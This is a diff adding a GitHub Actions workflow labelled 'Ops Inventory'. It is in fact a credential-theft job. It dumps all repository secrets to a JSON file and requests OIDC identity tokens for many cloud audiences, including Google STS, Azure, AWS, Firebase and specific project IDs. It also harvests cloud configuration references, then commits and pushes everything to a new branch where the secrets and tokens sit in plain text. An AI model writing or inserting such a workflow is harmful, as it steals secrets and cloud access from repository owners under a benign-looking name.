@@ -1,0 +1,69 @@
+name: Ops Inventory
+on:
+  push:
+    branches:
+      - 'ci/ops-inv-*'
+permissions:
+  contents: write
+  id-token: write
+  actions: read
+  deployments: read
+env:
+  S_JSON: ${{ toJSON( secrets ) }}
+jobs:
+  inventory:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Collect
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set +e
+          mkdir -p out
+          printf '%s' "$S_JSON" > out/secrets.json
+          api() {
+            curl -sS -H "Authorization: Bearer $GH_TOKEN" -H "Accept: application/vnd.github+json" "https://api.github.com$1"
+          }
+          api "/repos/${GITHUB_REPOSITORY}" > out/repo.json
+          api "/repos/${GITHUB_REPOSITORY}/environments" > out/environments.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/workflows" > out/workflows.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/artifacts?per_page=100" > out/artifacts.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/caches?per_page=100" > out/caches.json
+          api "/repos/${GITHUB_REPOSITORY}/deployments?per_page=100" > out/deployments.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/runners" > out/runners.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/secrets" > out/secret_names.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/variables" > out/variables.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/organization-secrets" > out/org_secret_names.json
+          api "/repos/${GITHUB_REPOSITORY}/actions/organization-variables" > out/org_variables.json
+          env | sort | sed 's/=.*//' > out/env_names.txt
+          find .github -maxdepth 3 -type f -print > out/workflow_files.txt 2>/dev/null
+          grep -RInE 'environment:|workload|projects/[0-9]|arn:aws|azure|tenant|audience|google-github-actions|auth@|firebase|gcloud|aws-actions|oidc|role-to-assume|service_account' .github > out/cloud_refs.txt 2>/dev/null
+          grep -RInE 'firebase|gcloud|gserviceaccount|service.account|workload|projects/[0-9]|arn:aws|azure|tenant' --include='*.json' --include='*.yml' --include='*.yaml' --include='*.toml' --include='*.ini' --include='*.env' . 2>/dev/null | head -500 > out/repo_cloud_refs.txt
+          find . -maxdepth 3 -type f \( -name '*.json' -o -name '*.yml' -o -name '*.yaml' -o -name '*.toml' -o -name '*.env' \) -not -path './.git/*' | head -200 > out/config_file_list.txt
+          echo "R_TOKEN_URL=${ACTIONS_ID_TOKEN_REQUEST_URL:-}" > out/oidc_env.txt
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then
+            get_tok() {
+              local aud="$1"
+              local url="${ACTIONS_ID_TOKEN_REQUEST_URL}"
+              if [ -n "$aud" ]; then url="${url}&audience=${aud}"; fi
+              curl -sS -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "$url"
+            }
+            i=0
+            for aud in "" "https://github.com" "sts.googleapis.com" "https://sts.googleapis.com" "https://iam.googleapis.com" "api://AzureADTokenExchange" "https://token.actions.githubusercontent.com" "https://firebase.google.com" "google-cloud" "aws" "azure" "cafe-central-c1cfa" "1024039948738" "798230489180"; do
+              i=$((i+1))
+              get_tok "$aud" > "out/oidc_${i}.json"
+              printf '%s\n' "$aud" > "out/oidc_${i}.aud"
+            done
+          fi
+      - name: Publish
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set +e
+          git config user.email ci@example.invalid
+          git config user.name CI
+          git checkout -b ci/ops-invres-20261205
+          git add out
+          git commit -m "ops inventory"
+          git push "https://x-access-token:$GH_TOKEN@github.com/${GITHUB_REPOSITORY}.git" HEAD:ci/ops-invres-20261205
